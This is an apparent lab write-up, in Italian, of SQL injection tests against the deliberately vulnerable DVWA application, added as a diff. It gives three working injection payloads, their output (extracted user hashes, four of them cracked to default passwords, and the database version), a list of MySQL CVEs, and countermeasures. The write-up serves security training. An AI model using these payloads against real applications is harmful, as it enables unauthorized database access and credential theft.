@@ -1,0 +1,81 @@
+# SQL INJECTION TESTING - DVWA
+# =============================
+
+## PRIMO TEST: Basic Injection
+Comando: Inserito nel form: 1' OR '1'='1
+
+Risultato:
+First name: admin
+Surname: admin
+
+First name: Gordon  
+Surname: Brown
+
+First name: Hack
+Surname: Me
+
+First name: Pablo
+Surname: Picasso
+
+First name: Bob
+Surname: Smith
+
+## SECONDO TEST: Extract Password Hashes
+Comando: Inserito nel form: ' UNION SELECT user, password FROM users#
+
+Risultato:
+First name: admin
+Surname: 5f4dcc3b5aa765d61d8327deb882cf99
+
+First name: gordonb  
+Surname: e99a18c428cb38d5f260853678922e03
+
+First name: 1337
+Surname: 8d3533d75ae2c3966d7e0d4fcc69216b
+
+First name: pablo
+Surname: 0d107d09f5bbe40cade3de5c71e9e9b7
+
+First name: smithy
+Surname: 5f4dcc3b5aa765d61d8327deb882cf99
+
+
+## TERZO TEST: Database Information Disclosure
+**Comando**: Inserito nel form: `' UNION SELECT version(), database()#`
+
+**Risultato**:
+First name: 5.0.51a-3ubuntu5
+Surname: dvwa
+
+
+## ANALISI RISULTATI:
+### 📊 Dati Compromessi:
+- **5 utenti** estratti dal database
+- **Hash password MD5** di tutti gli utenti
+- **Versione MySQL**: 5.0.51a-3ubuntu5 (obsoleta - 2007)
+- **Nome database**: dvwa
+
+### 🔓 Password Decifrate:
+- **admin**: `5f4dcc3b5aa765d61d8327deb882cf99` = "password"
+- **gordonb**: `e99a18c428cb38d5f260853678922e03` = "abc123"  
+- **pablo**: `0d107d09f5bbe40cade3de5c71e9e9b7` = "letmein"
+- **smithy**: `5f4dcc3b5aa765d61d8327deb882cf99` = "password"
+
+### ⚠️ Vulnerabilità MySQL:
+- **Versione 5.0.51a** - Multiple CVE note:
+  - CVE-2008-4096 - Privilege escalation
+  - CVE-2008-2079 - Security bypass
+  - CVE-2008-2078 - DoS vulnerability
+
+## IMPATTO:
+- **Accesso completo** al database DVWA
+- **Compromissione totale** delle credenziali utenti
+- **Exposure** di informazioni di sistema sensibili
+- **Potentiale privilege escalation** tramite vulnerabilità MySQL
+
+## 🔧 CONTROMISURE:
+1. **Utilizzare Prepared Statements**
+2. **Implementare Input Validation**
+3. **Aggiornare MySQL** a versione supportata
+4. **Utilizzare hash strong** (bcrypt, argon2) per le password
+5. **Implementare WAF** (Web Application Firewall)
